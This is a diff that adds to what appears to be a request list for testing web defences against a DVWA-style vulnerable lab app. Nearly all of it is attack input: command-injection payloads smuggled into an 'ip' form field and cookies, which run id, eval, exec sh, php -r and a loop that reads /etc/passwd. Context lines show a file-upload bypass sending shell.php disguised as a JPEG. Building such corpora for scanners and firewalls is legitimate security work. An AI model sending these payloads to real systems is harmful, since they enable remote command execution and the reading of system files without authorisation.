@@ -6905,3 +6905,26 @@ GET / header="Cookie: page=/hackable/uploads/shell.php"
 GET /hackable/uploads/shell.php.jpg
 GET /uploads/payload.phtml.png
 POST /upload header="Content-Type: multipart/form-data; boundary=X" bodyhex=2d2d580d0a436f6e74656e742d446973706f736974696f6e3a20666f726d2d646174613b206e616d653d2266696c65223b2066696c656e616d653d227368656c6c2e7068702e6a7067220d0a436f6e74656e742d547970653a20696d6167652f6a7065670d0a0d0affd8ffe000104a46494600010100000100010000ffd90d0a2d2d582d2d0d0a
+
+# --- BaaRai/ARTEX round-2 intruder follow-up (2026-12-26): POSIX/Bash shell
+#     builtins (`;set`, `;cd /;cd etc`, `;read a<index.php`, `;export`, `;eval`,
+#     `;exec`, `;source /...`), control-flow loops and conditionals (`while :;do
+#     php -r ...;break;done`, `while read -r l;do echo "$l";done<passwd`),
+#     control-keyword command positions (`;do php`, `;then id`), and subshells. ---
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bset&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bexport&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bdeclare+-x&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bcd+%2F%3Bcd+etc%3Bwhile+read+-r+l%3Bdo+echo+%22%24l%22%3Bdone%3Cpasswd&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bread+a%3Cindex.php%3Bset&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bwhile+%3A%3Bdo+php+-v%3Bbreak%3Bdone&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bwhile+%3A%3Bdo+php+-r+%27echo+1%3B%27%3Bbreak%3Bdone&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bfor+x+in+1%3Bdo+echo+%24x%3Bdone&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bif+true%3Bthen+id%3Bfi&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Beval+%27id%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bexec+sh&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3Bsource+%2Fetc%2Fprofile&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3B.+%2Fetc%2Fprofile&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3B%28php+-v%29&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3B%7B+echo+ok%3B+%7D&Submit=Submit"
+GET / header="Cookie: cmd=127.0.0.1%3Bset"
+GET / header="Cookie: cmd=127.0.0.1%3Bwhile%20%3A%3Bdo%20php%20-v%3Bbreak%3Bdone"
